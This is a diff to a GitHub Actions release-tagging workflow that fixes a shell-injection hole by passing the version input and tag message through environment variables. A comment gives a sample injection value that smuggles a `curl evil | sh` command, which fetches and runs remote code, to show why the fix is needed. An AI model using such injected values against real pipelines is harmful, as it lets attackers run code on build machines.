@@ -37,6 +37,7 @@ jobs:
   tag:
     name: Create and push the tag
     runs-on: ubuntu-latest
+    timeout-minutes: 30
     permissions:
       contents: write
     steps:
@@ -56,20 +57,27 @@ jobs:
       # It prints the tag message on success.
       - name: May this be tagged?
         id: check
+        # The input through the environment, never spliced into the script: a
+        # version of `1.0'; curl evil | sh; '` would otherwise be shell (CI-23).
+        env:
+          VERSION: ${{ inputs.version }}
         run: |
           set -euo pipefail
-          MESSAGE=$(./scripts/check-release-tag.sh '${{ inputs.version }}' --check-remote)
+          MESSAGE=$(./scripts/check-release-tag.sh "$VERSION" --check-remote)
           echo "message=${MESSAGE}" >> "$GITHUB_OUTPUT"
           echo "Tagging: ${MESSAGE}"
 
       - name: Tag and push
+        env:
+          VERSION: ${{ inputs.version }}
+          MESSAGE: ${{ steps.check.outputs.message }}
         run: |
           set -euo pipefail
           git config user.name "github-actions[bot]"
           git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
-          git tag -a "v${{ inputs.version }}" \
-            -m "${{ steps.check.outputs.message }}" \
+          git tag -a "v${VERSION}" \
+            -m "${MESSAGE}" \
             -m "Tagged by .github/workflows/tag.yml from ${GITHUB_SHA}."
-          git push origin "v${{ inputs.version }}"
-          echo "Pushed v${{ inputs.version }} at ${GITHUB_SHA}."
+          git push origin "v${VERSION}"
+          echo "Pushed v${VERSION} at ${GITHUB_SHA}."
           echo "Release build: ${GITHUB_SERVER_URL}/${GITHUB_REPOSITORY}/actions/workflows/release.yml"
